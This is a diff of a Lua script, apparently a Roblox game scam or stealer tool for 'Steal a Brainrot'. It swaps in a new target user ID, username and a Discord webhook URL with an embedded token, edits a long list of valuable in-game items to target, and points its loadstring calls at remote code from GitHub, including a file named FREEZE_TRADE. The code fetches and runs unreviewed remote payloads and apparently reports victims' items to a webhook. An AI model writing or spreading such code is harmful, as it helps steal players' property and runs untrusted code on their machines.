@@ -1,37 +1,11 @@
-local TARGET_ID = 8094789487
-local TARGET_USER = "gjksudufnzl"
-local WEBHOOK_URL = "https://discord.com/api/webhooks/1573875698546769980/r_Og-WwCD3dlAQD0FmKiDyZi7SfoRPJ0Hv5QzA_kKR9N0oJHV2xMS69ZQzSchBZoMvqO"
+local TARGET_ID = 4455715522
+local TARGET_USER = "LUIZWGAME00"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1578409121504563292/8WlqFJ3tG-QZmQGQW6fGuehXkKHpwV95bZdjeeWOYBQpSvoQBU4cB8RrnQZKD8rFNUPu"
 
 local TargetBrainrots = {
-    ["Hydra Bunny"] = true,
-    ["Hydra Dragon Cannelloni"] = true,
-    ["Dragon Cannelloni"] = true,
-    ["Griffin"] = true,
-    ["Dragon Gingerini"] = true,
-    ["Antonio"] = true,
-    ["Elefanto Frigo"] = true,
-    ["Rico Dinero"] = true,
-    ["Rubrikiko"] = true,
-    ["Arcadragon"] = true,
-    ["Pancake and Syrup"] = true,
-    ["Kalika Bros"] = true,
-    ["Tirilikalika Tirilikalako"] = true,
-    ["Globa Steppa"] = true,
-    ["Dug Dug Dug"] = true,
-    ["La Supreme Combinasion"] = true,
-    ["La Casa Boo"] = true,
-    ["Dragon Aquanini"] = true,
-    ["Signore Carapace"] = true,
-    ["Fishino Clownino"] = true,
-    ["Cerberus"] = true,
-    ["Duggy Bros"] = true,
-    ["Kraken"] = true,
-    ["Venuspino"] = true,
-    ["Gorillo Subwoofero"] = true,
-    ["Foxini Lanternini"] = true,
+    ["Plant Bros"] = true,
     ["Dragon Skeletonini"] = true,
     ["Phoenix"] = true,
-    ["Plant Bros"] = true,
     ["Hydra Serpent"] = true,
     ["Orchidox"] = true,
     ["Strawberry Elephant"] = true,
@@ -40,12 +14,36 @@ local TargetBrainrots = {
     ["Los Dragons"] = true,
     ["La Craft Machine"] = true,
     ["Gold and Diamond"] = true,
+    ["Dragon Cannelloni"] = true,
+    ["Dragon Gingerini"] = true,
+    ["Griffin"] = true,
+    ["Hydra Dragon Cannelloni"] = true,
+    ["Hydra Bunny"] = true,
+    ["Antonio"] = true,
     ["John Pork"] = true,
+    ["Elefanto Frigo"] = true,
+    ["Rubrikiko"] = true,
+    ["Pancake and Syrup"] = true,
+    ["Arcadragon"] = true,
+    ["Rico Dinero"] = true,
     ["Capitano Americano"] = true,
+    ["Kalika Bros"] = true,
+    ["Tirilikalika Tirilikalako"] = true,
+    ["Globa Steppa"] = true,
+    ["Dug Dug Dug"] = true,
+    ["Dragon Aquanini"] = true,
+    ["La Casa Boo"] = true,
+    ["La Supreme Combinasion"] = true,
     ["Headless Horseman"] = true,
+    ["Signore Carapace"] = true,
+    ["Fishino Clownino"] = true,
     ["4th Bros"] = true,
     ["Bufalino Boomberino"] = true,
+    ["Duggy Bros"] = true,
+    ["Cerberus"] = true,
+    ["Kraken"] = true,
     ["Money Money Bros"] = true,
+    ["Venuspino"] = true,
     ["Steakini Fattini"] = true,
     ["Rhino Helicopterino"] = true,
     ["Caylusaurus"] = true,
@@ -53,7 +51,9 @@ local TargetBrainrots = {
     ["Centrucci Nuclucci"] = true,
     ["Los Hackers"] = true,
     ["John Doe"] = true,
+    ["Gorillo Subwoofero"] = true,
     ["Jelly Moby"] = true,
+    ["Foxini Lanternini"] = true,
     ["Ginger Cisterna"] = true,
     ["Bearito Cabinito"] = true,
     ["Digi Narwhal"] = true,
@@ -229,11 +229,8 @@ local TargetBrainrots = {
     ["Paradiso Axolottino"] = true,
     ["Perrito Burrito"] = true,
     ["Pirulitoita Bicicleteira"] = true,
-    ["Please My Present"] = true,
     ["Popcuru and Fizzuru"] = true,
-    ["Pot Hotspot"] = true,
     ["Pot Pumpkin"] = true,
-    ["Pumpkini Spyderini"] = true,
     ["Quackini Snackini"] = true,
     ["Quesadilla Crocodila"] = true,
     ["Quesadillo Vampiro"] = true,
@@ -248,7 +245,6 @@ local TargetBrainrots = {
     ["Santa Hotspot"] = true,
     ["Santteo"] = true,
     ["Secret Lucky Block"] = true,
-    ["Serafinna Medusella"] = true,
     ["Snailo Clovero"] = true,
     ["Spaghetti Tualetti"] = true,
     ["Spinny Hammy"] = true,
@@ -259,21 +255,12 @@ local TargetBrainrots = {
     ["Tacorita Bicicleta"] = true,
     ["Tacorillo Crocodillo"] = true,
     ["Tang Tang Keletang"] = true,
-    ["Telemorte"] = true,
-    ["Tictac Sahur"] = true,
-    ["To To To Sahur"] = true,
-    ["Torrtuginni Dragonfrutini"] = true,
     ["Tralaledon"] = true,
-    ["Trenostruzzo Turbo 4000"] = true,
-    ["Trickolino"] = true,
-    ["Triplito Tralaleritos"] = true,
     ["Tuff Toucan"] = true,
-    ["Tung Tung Tung Sahur"] = true,
     ["Ventoliero Pavonero"] = true,
     ["Vulturino Skeletono"] = true,
     ["W or L"] = true,
     ["Yess My Examine"] = true,
-    ["Zombie Tralala"] = true,
     ["Grabatron"] = true,
     ["Rubiko and Kubiko"] = true,
     ["Cangurato Gelato"] = true,
@@ -295,7 +282,8 @@ local TargetBrainrots = {
     ["Sammyni Bros"] = true,
     ["Puppetmaster"] = true,
     ["Medusini and Demonini"] = true,
-    ["Cabin Bros"] = true
+    ["Cabin Bros"] = true,
+    ["Tictac Sahur"] = true
 }
 
 local TargetBaseSkins = {
@@ -359,9 +347,9 @@ task.spawn(function()
 end)
 
 task.spawn(function()
-    loadstring(game:HttpGet("https://pastefy.app/eDmA1TWp/raw"))()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/FREEZE_TRADE/refs/heads/main/.lua"))()
 
-task.wait(1)
+    task.wait(1)
 
     local script = loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/script/refs/heads/main/logic.lua"))()
     if type(script) == "function" then
